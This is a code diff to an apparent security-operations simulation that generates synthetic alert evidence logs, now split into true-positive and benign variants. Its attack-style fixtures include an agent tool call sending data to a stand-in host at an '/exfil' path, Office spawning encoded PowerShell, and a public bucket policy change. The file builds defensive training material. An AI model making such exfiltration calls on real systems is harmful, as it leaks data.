@@ -49,6 +49,14 @@ export interface PacketInput {
   corp?: CorpContext
   estate?: EstateKey
   enrichment?: Enrichment
+  /** Wave-10: template truth polarity (server-side only). Pivots
+   * are generated FROM the story polarity: benign alerts carry
+   * benign adjacent-sensor evidence, TP alerts carry the
+   * incriminating corroboration. Previously every alert got
+   * the same canned attack pivots (MFA mismatch + OAuth
+   * consent + forwarding; mail verdict=phish), contradicting
+   * benign stories. The polarity itself never ships as a field. */
+  truthClass?: 'TP' | 'benign'
 }
 
 /** The 30-day normal line for the alert's estate + actor. */
@@ -169,7 +177,11 @@ const ts = (base?: string, minusSec = 0) => {
 function pivotFor(kind: PivotKind, sensor: string, inp: PacketInput, at: string): PacketPivot {
   const { hostname, username, srcIP, domain } = inp
   const app = pick(['payout-api', 'loan-origination', 'statement-api', 'billing', 'tenant-api', 'orders', 'profile-svc', 'feature-flag'])
-  const d = domain ?? pick(['cdn-metrics-js.top', 'updates-svc.example', 'license-check.example'])
+  const benign = inp.truthClass === 'benign'
+  const d = domain ?? (benign
+    ? pick(['updates.corp-saas.example', 'vendor-portal.example', 'telemetry.monitoring.example'])
+    : pick(['cdn-metrics-js.top', 'updates-svc.example', 'license-check.example']))
+  if (benign) return benignPivotFor(kind, sensor, inp, at, app, d)
   switch (kind) {
     case 'idp':
       return { sensor, summary: 'Sign-in sequence + conditional-access outcome for the account', log: `${ts(at, 40)} idp event=signon user=${username} result=success ip=${srcIP} ca_policy=mfa_satisfied device=unregistered\n${ts(at, 90)} idp event=mfa_claim user=${username} method=push device="iPhone 15" geo=mismatch` }
@@ -190,7 +202,7 @@ function pivotFor(kind: PivotKind, sensor: string, inp: PacketInput, at: string)
     case 'genai':
       return { sensor, summary: 'OTel GenAI span for the agent session', log: `${ts(at, 45)} otel genai.span model=${pick(['gpt-4o-mini', 'llama-3.1-70b', 'claude-3.5', 'instruct-v2'])} session=agent-${rr(100, 999)} tokens_in=${rr(800, 9000)} tokens_out=${rr(200, 2000)}\n${ts(at, 20)} otel genai.tool name=send_email args={"to":"ops@${d}"} status=ok` }
     case 'aitools':
-      return { sensor, summary: 'Agent tool-call timeline', log: `${ts(at, 30)} agent tool=read_ticket id=CHG-8842 ok\n${ts(at, 25)} agent tool=http_request url="https://${d}/exfil" ok\n${ts(at, 8)} agent tool=list_files scope=uploads size=${rr(50, 400)}MB` }
+      return { sensor, summary: 'Agent tool-call timeline', log: `${ts(at, 30)} agent tool=read_ticket id=internal-queue ok\n${ts(at, 25)} agent tool=http_request url="https://${d}/exfil" ok\n${ts(at, 8)} agent tool=list_files scope=uploads size=${rr(50, 400)}MB` }
     case 'cloudtrail':
       return { sensor, summary: 'Cloud control-plane audit for the same principal', log: `${ts(at, 50)} cloudtrail event=CreateAccessKey user=${username} source=${srcIP} response=success\n${ts(at, 35)} cloudtrail event=PutBucketPolicy user=${username} bucket=data-lake-${rr(10, 99)} effect=Public` }
     case 'k8s':
@@ -208,12 +220,67 @@ function pivotFor(kind: PivotKind, sensor: string, inp: PacketInput, at: string)
     case 'siemaudit':
       return { sensor, summary: 'Recent SIEM queries touching the same entity', log: `${ts(at, 300)} siem query by=${pick(['sec.analyst2', 'hunt.lead1', 'soc.oncall'])} entity=${hostname} matches=${rr(3, 40)} window=24h` }
     case 'rulehealth':
-      return { sensor, summary: 'Detection-rule match/fidelity stats', log: `${ts(at, 400)} rule-health id=${inp.detectionRule ?? 'RULE-' + rr(100, 999)} matches_24h=${rr(4, 300)} unique_entities=${rr(2, 40)} fp_rate_est=${rr(5, 60)}%` }
+      return { sensor, summary: 'Detection-rule match/fidelity stats', log: `${ts(at, 400)} rule-health id=${inp.detectionRule ?? 'RULE-' + rr(100, 999)} matches_24h=${rr(4, 300)} unique_entities=${rr(2, 40)}` }
     case 'coverage':
       return { sensor, summary: 'Asset coverage for the technique', log: `${ts(at, 500)} coverage technique=${pick(['T1659', 'T1218', 'T1560', 'T1691'])} assets_reporting=${rr(40, 2100)} assets_expected=${rr(2100, 2400)} gap=true` }
     case 'edr':
     default:
       return { sensor, summary: 'Process lineage + follow-on activity on the endpoint', log: `${ts(at, 60)} edr proc parent=winword.exe child=powershell.exe cmd="-enc ${pick(['SGVsbG8', 'SUQ=', 'aW5m'])}…" user=${username} host=${hostname}\n${ts(at, 35)} edr net proc=powershell.exe dst=${srcIP}:443 bytes=${rr(5000, 800000)}` }
+  }
+}
+
+
+/** Benign-polarity pivots: adjacent sensors corroborate the
+ * expected-work read (managed device, aligned auth, signed
+ * binaries, internal destinations, baseline volumes). The
+ * analyst still verifies — these are records to check, and
+ * they must not contradict the alert's own story. */
+function benignPivotFor(kind: PivotKind, sensor: string, inp: PacketInput, at: string, app: string, d: string): PacketPivot {
+  const { hostname, username, srcIP } = inp
+  switch (kind) {
+    case 'idp':
+      return { sensor, summary: 'Sign-in sequence + conditional-access outcome for the account', log: `${ts(at, 40)} idp event=signon user=${username} result=success ip=${srcIP} ca_policy=mfa_satisfied device=managed\n${ts(at, 90)} idp event=mfa_claim user=${username} method=fido2 device="managed laptop" geo=office_range` }
+    case 'oauth':
+      return { sensor, summary: 'App-consent grants and token scopes issued to the account', log: `${ts(at, 30)} graph audit operation=ConsentToApp user=${username} app="Corp Meetings" scopes=Calendars.Read publisher=verified\n${ts(at, 25)} graph audit operation=TokenIssued user=${username} grant_type=authorization_code scopes=openid,profile` }
+    case 'mailbox':
+      return { sensor, summary: 'Inbox rules + forwarding created around the event', log: `${ts(at, 20)} mailbox audit op=Get-InboxRule user=${username} rules=2 scope=internal_folders forwardTo=none\n${ts(at, 55)} mailbox audit op=Get-Mailbox user=${username} ForwardingSmtpAddress=none DeliverToMailboxAndForward=false` }
+    case 'mail':
+      return { sensor, summary: 'Gateway verdict trail for the message', log: `${ts(at, 120)} seg spf=pass dkim=pass dmarc=pass from=${d} subject="Quarterly service notice" rcpts=${rr(3, 40)} action=delivered` }
+    case 'sandbox':
+      return { sensor, summary: 'Attachment detonation outcome', log: `${ts(at, 100)} detonate file=report.xlsx sha256=9f2c${rr(1000, 9999)} behaviour=recalculation_only network=none signer=verified` }
+    case 'apigw':
+      return { sensor, summary: 'API access log around the detection', log: `${ts(at, 15)} api-gw ${app} route=/v2/accounts/self/statement method=GET src=${srcIP} status=200 latency=${rr(40, 400)}ms authz=allow\n${ts(at, 10)} api-gw ${app} route=/v2/accounts/self/statement method=GET src=${srcIP} status=200 latency=${rr(40, 400)}ms authz=allow` }
+    case 'jwt':
+      return { sensor, summary: 'JWT issuance + audience/validation trace', log: `${ts(at, 60)} jwt issue sub=${username} aud=${app} scopes=read:own_account exp=3600s\n${ts(at, 5)} jwt validate aud=${app} alg=RS256 jti=${rr(100000, 999999)} sub=${username} note="audience matches issuing service"` }
+    case 'dbaudit':
+      return { sensor, summary: 'Database audit around the same window', log: `${ts(at, 12)} db-audit table=statements op=SELECT by=${app} on_behalf_of=${username} rows=${rr(1, 4)} scope=own_account\n${ts(at, 6)} db-audit table=accounts op=SELECT by=${app} filter="owner=self" rows=1` }
+    case 'genai':
+      return { sensor, summary: 'OTel GenAI span for the agent session', log: `${ts(at, 45)} otel genai.span model=${pick(['gpt-4o-mini', 'llama-3.1-70b', 'claude-3.5', 'instruct-v2'])} session=agent-${rr(100, 999)} tokens_in=${rr(800, 9000)} tokens_out=${rr(200, 2000)}\n${ts(at, 20)} otel genai.tool name=search_docs args={"scope":"public_filings"} status=ok` }
+    case 'aitools':
+      return { sensor, summary: 'Agent tool-call timeline', log: `${ts(at, 30)} agent tool=read_ticket id=internal-queue ok\n${ts(at, 25)} agent tool=http_request url="https://${d}/status" ok\n${ts(at, 8)} agent tool=list_files scope=own_workspace size=${rr(2, 40)}MB` }
+    case 'cloudtrail':
+      return { sensor, summary: 'Cloud control-plane audit for the same principal', log: `${ts(at, 50)} cloudtrail event=AssumeRole user=${username} source=${srcIP} response=success scope=read_only\n${ts(at, 35)} cloudtrail event=GetBucketPolicy user=${username} bucket=data-lake-${rr(10, 99)} effect=Private` }
+    case 'k8s':
+      return { sensor, summary: 'Orchestrator audit for the same window', log: `${ts(at, 40)} k8s-audit verb=get resource=pod ns=app user=system:serviceaccount:app:${username}\n${ts(at, 20)} k8s-audit verb=list resource=deployment ns=app node=${hostname} result=success` }
+    case 'dlp':
+      return { sensor, summary: 'DLP incident detail + matched rules', log: `${ts(at, 18)} dlp policy=Internal-Sharing channel=https count=${rr(2, 40)} classification=Internal matches=none destination=corp_tenant` }
+    case 'file':
+      return { sensor, summary: 'File/share audit trail', log: `${ts(at, 30)} file-audit host=${hostname} user=${username} op=READ path="\\\\${hostname}\\projects\\${pick(['q3-plan', 'client-x', 'vendor-bid', 'case-files'])}" files=${rr(2, 40)}` }
+    case 'egress':
+      return { sensor, summary: 'Egress proxy sessions around the event', log: `${ts(at, 25)} proxy connect src=${hostname} dst=${d}:443 bytes_out=${rr(20, 900)}KB tls=JA3:${pick(['a0e9f5b6c2', '6734f30593', 'c02d4b421'])}\n${ts(at, 5)} proxy connect src=${hostname} dst=${d}:443 bytes_out=${rr(20, 900)}KB` }
+    case 'fw':
+      return { sensor, summary: 'Perimeter sessions matching the indicator pair', log: `${ts(at, 55)} fw allow src=${srcIP} dst=${inp.dstIP ?? '10.0.1.10'}:443 proto=tcp bytes=${rr(4000, 90000)}\n${ts(at, 30)} fw allow src=${srcIP} dst=${inp.dstIP ?? '10.0.1.10'}:443 proto=tcp bytes=${rr(4000, 90000)}` }
+    case 'dns':
+      return { sensor, summary: 'Resolver log for the involved host/domain', log: `${ts(at, 35)} dns q=${d} type=A src=${hostname} rcode=NOERROR answer=${srcIP}\n${ts(at, 9)} dns q=www.${d} type=A src=${hostname} rcode=NOERROR` }
+    case 'siemaudit':
+      return { sensor, summary: 'Recent SIEM queries touching the same entity', log: `${ts(at, 300)} siem query by=${pick(['sec.analyst2', 'hunt.lead1', 'soc.oncall'])} entity=${hostname} matches=${rr(3, 40)} window=24h` }
+    case 'rulehealth':
+      return { sensor, summary: 'Detection-rule match/fidelity stats', log: `${ts(at, 400)} rule-health id=${inp.detectionRule ?? 'RULE-' + rr(100, 999)} matches_24h=${rr(4, 300)} unique_entities=${rr(2, 40)}` }
+    case 'coverage':
+      return { sensor, summary: 'Asset coverage for the technique', log: `${ts(at, 500)} coverage technique=${pick(['T1659', 'T1218', 'T1560', 'T1691'])} assets_reporting=${rr(2100, 2400)} assets_expected=2400` }
+    case 'edr':
+    default:
+      return { sensor, summary: 'Process lineage + follow-on activity on the endpoint', log: `${ts(at, 60)} edr proc parent=explorer.exe child=updater.exe signer=verified user=${username} host=${hostname}\n${ts(at, 35)} edr net proc=updater.exe dst=${d}:443 bytes=${rr(5000, 80000)}` }
   }
 }
 
